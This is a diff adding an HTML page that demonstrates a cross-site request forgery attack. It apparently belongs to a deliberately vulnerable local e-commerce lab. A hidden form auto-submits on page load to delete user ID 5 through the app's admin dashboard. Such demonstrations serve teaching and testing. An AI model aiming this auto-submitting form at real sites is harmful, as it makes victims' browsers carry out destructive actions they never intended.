@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CSRF Delete User Demonstration</title>
+</head>
+<body>
+    <h2>CSRF Attack Demo: Delete User</h2>
+    <p>This page simulates an attacker’s website. If the victim is logged in to the target app, the hidden request below will execute automatically.</p>
+
+    <!-- Malicious auto-submitting form -->
+    <form action="http://localhost/ecommerce-vuln/admin-dashboard.php" method="POST" id="csrfForm">
+        <!-- The attacker chooses the victim user ID -->
+        <input type="hidden" name="user_id" value="5">
+    </form>
+
+    <script>
+        // Automatically submit the form when the page loads
+        document.getElementById('csrfForm').submit();
+    </script>
+</body>
+</html>
